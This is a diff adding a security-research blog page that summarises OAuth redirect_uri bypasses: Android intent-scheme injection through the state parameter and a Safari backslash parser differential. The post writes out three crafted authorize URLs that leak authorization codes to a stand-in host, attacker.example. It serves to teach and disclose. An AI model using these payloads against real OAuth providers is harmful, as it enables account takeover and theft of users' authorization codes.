@@ -1,0 +1,40 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Never More — Is Hostname Validation Enough? Exploring Unusual OAuth Attack Vectors</title>
+<meta name="description" content="A public field notebook of web security research: walkthroughs, bypasses, and hard-won notes on XSS, auth, SSRF, injection, cloud, and the odd browser escape.">
+<link rel="stylesheet" href="../theme.css">
+</head>
+<body class="section-post" id="top">
+<header class="topbar">
+<div class="topbar-inner">
+<a class="brand" href="../index.html"><span class="brand-orb"><img src="../assets/chrome/emblem.jpg" alt=""></span><span class="brand-text"><span class="brand-name">nevermore</span><span class="brand-sub">Security Research / Field Notes</span></span></a>
+<nav class="nav-pills" aria-label="Blog sections"><a class="nav-pill" href="../index.html">Home</a><a class="nav-pill" href="../archive.html">Archive</a><a class="nav-pill" href="../about.html">About</a></nav>
+<div class="top-right"><span class="top-pill">19 posts · 12 topics</span><span class="rank-orb" aria-hidden="true">S</span></div>
+</div>
+</header>
+<aside class="dock" aria-label="Quick navigation"><a class="dock-link" href="../index.html"><b>HM</b><span>HOME</span></a><a class="dock-link" href="../archive.html"><b>AR</b><span>ARCH</span></a><a class="dock-link" href="../about.html"><b>AB</b><span>ABOUT</span></a><span class="dock-line" aria-hidden="true"></span><a class="dock-link" href="#top" aria-label="Back to top"><b>✦</b><span>TOP</span></a></aside>
+<main class="page">
+<header class="page-header"><div class="kicker"><span class="dot-green" aria-hidden="true"></span>DISPATCH // AUTH</div><h1 class="page-title">Is Hostname Validation Enough? Exploring Unusual OAuth Attack Vectors</h1><p class="page-totals">Dec 29, 2026 · Auth · 1 min read · <a class="inline-link" href="../index.html">back to home</a></p></header>
+<div class="reading-layout"><aside class="panel-double reading-rail"><div class="panel-kicker">DISPATCH DETAILS</div><dl class="meta-list"><div class="meta-row"><dt>Date</dt><dd>Dec 29, 2026</dd></div><div class="meta-row"><dt>Topic</dt><dd>Auth</dd></div><div class="meta-row"><dt>Tags</dt><dd>#oauth, #redirect-uri, #android, #intent, #parser-differential, #backslash, #safari, #auth</dd></div><div class="meta-row"><dt>Source</dt><dd><a class="inline-link" href="https://blog.voorivex.team/is-hostname-validation-enough-unusual-oauth-attack-vectors" target="_blank" rel="noopener noreferrer">blog.voorivex.team ↗</a></dd></div><div class="meta-row"><dt>Length</dt><dd>149 words · 1 min</dd></div></dl><div class="rail-divider"></div><a class="inline-link" href="../archive.html">back to archive</a></aside><div class="reading-main"><article class="panel-double note-panel post-panel"><div class="hunt-content"><p>Pattern: provider validates <code class="inline-code" dir="ltr">new URL(redirect_uri).hostname === &quot;&lt;allowed&gt;&quot;</code> then redirects to <code class="inline-code" dir="ltr">redirect_uri + &quot;?code=&quot; + code + &quot;&amp;state=&quot; + state</code> (state raw or <code class="inline-code" dir="ltr">encodeURIComponent</code>). Android new intent format (needs raw state to inject <code class="inline-code" dir="ltr">#Intent;</code>):</p>
+<pre dir="ltr"><code>http://target/authorize?client_id=&lt;id&gt;&amp;redirect_uri=intent://allowed.example&amp;state=%23Intent;scheme=https://attacker.example/;end</code></pre>
+<p>Android strips <code class="inline-code" dir="ltr">intent:</code>, prepends <code class="inline-code" dir="ltr">scheme</code> + <code class="inline-code" dir="ltr">:</code> -&gt; <code class="inline-code" dir="ltr">https://attacker.example/://allowed.example?code=...</code>; allowed host becomes a path, code goes to attacker. Android old intent format (works with <code class="inline-code" dir="ltr">encodeURIComponent</code>, where <code class="inline-code" dir="ltr">)</code> survives and <code class="inline-code" dir="ltr">;</code> -&gt; <code class="inline-code" dir="ltr">%3B</code>):</p>
+<pre dir="ltr"><code>http://target/authorize?client_id=&lt;id&gt;&amp;redirect_uri=intent://allowed.example/%23extras(Sbrowser_fallback_url=https://attacker.example/?c=&amp;state=)</code></pre>
+<p>The <code class="inline-code" dir="ltr">state</code> value <code class="inline-code" dir="ltr">)</code> closes <code class="inline-code" dir="ltr">extras</code>, so provider-appended <code class="inline-code" dir="ltr">?code=...</code> lands inside <code class="inline-code" dir="ltr">browser_fallback_url</code>; no installed handler -&gt; Chrome opens fallback URL. Backslash parser differential in Safari 3xx <code class="inline-code" dir="ltr">Location</code>: WHATWG <code class="inline-code" dir="ltr">new URL()</code> ends host at <code class="inline-code" dir="ltr">\</code>, RFC 3986 parser ends host only at <code class="inline-code" dir="ltr">/ ? #</code>.</p>
+<pre dir="ltr"><code>http://target/authorize?client_id=&lt;id&gt;&amp;redirect_uri=https://allowed.example\@attacker.example/cb</code></pre>
+<p>Validator reads host <code class="inline-code" dir="ltr">allowed.example</code>; Safari&#x27;s Location parser reads username <code class="inline-code" dir="ltr">allowed.example\</code> and host <code class="inline-code" dir="ltr">attacker.example</code>; code delivered to attacker. Neither vector needs an installed attacker app; only a hostname check leaves scheme, path, query, fragment, and parser choice uncontrolled.</p></div></article><div class="pager"><a class="pager-link" href="voorivex-ping-fragment-leak.html"><span>← newer</span><b>Ping Me to Take You Over: One Click, One Redirect, Zero JavaScript</b></a><a class="pager-link" href="voorivex-oauth-double-decode.html"><span>older →</span><b>Story of Abusing a Fully Secured redirect_uri in an OAuth Flow</b></a></div></div></div><section class="related-section"><div class="sec-head"><span class="sig">◈ ✧</span><h2>Related dispatches</h2><span class="cnt">01</span><span class="note">More in Auth</span></div><div class="cards-grid post-grid"><a class="item-card post-card" href="voorivex-oauth-double-decode.html" data-topic="auth" data-tags="account-takeover auth double-decode oauth parser-differential redirect-uri" data-search="story of abusing a fully secured redirect_uri in an oauth flow auth oauth redirect-uri double-decode parser-differential account-takeover auth precondition: provider validates redirect uri host after one decode, then a function decodes again before 301 redirect (location: ...?code=&lt;code &amp;state=...). standard tricks (?/ path, domain substitution, @… blog.voorivex.team"><div class="post-card-top"><span class="vuln-pill">Auth</span><time class="post-date" datetime="2026-12-29">Dec 29, 2026</time></div><h3 class="post-title">Story of Abusing a Fully Secured redirect_uri in an OAuth Flow</h3><p class="post-excerpt">Precondition: provider validates redirect uri host after one decode, then a function decodes again before 301 redirect (Location: ...?code=&lt;code &amp;state=...). Standard tricks (?/ path, domain substitution, @…</p><div class="post-tags"><span class="post-tag">#oauth</span><span class="post-tag">#redirect-uri</span><span class="post-tag">#double-decode</span><span class="post-tag">#parser-differential</span><span class="post-tag">#account-takeover</span></div><div class="post-card-foot"><span class="post-meta">1 min read</span><span class="post-open">read dispatch →</span></div></a></div></section>
+</main>
+<footer class="site-footer">
+<div class="footer-inner">
+<div class="panel-double footer-panel">
+<div class="footer-top">
+<span class="footer-note"><span class="dot-green" aria-hidden="true"></span>Built from Markdown · No trackers · Static on GitHub Pages</span>
+<nav class="footer-nav" aria-label="Footer sections"><a class="footer-link" href="../index.html">Home</a><a class="footer-link" href="../archive.html">Archive</a><a class="footer-link" href="../about.html">About</a></nav>
+</div>
+</div>
+</div>
+</footer>
+</body>
+</html>
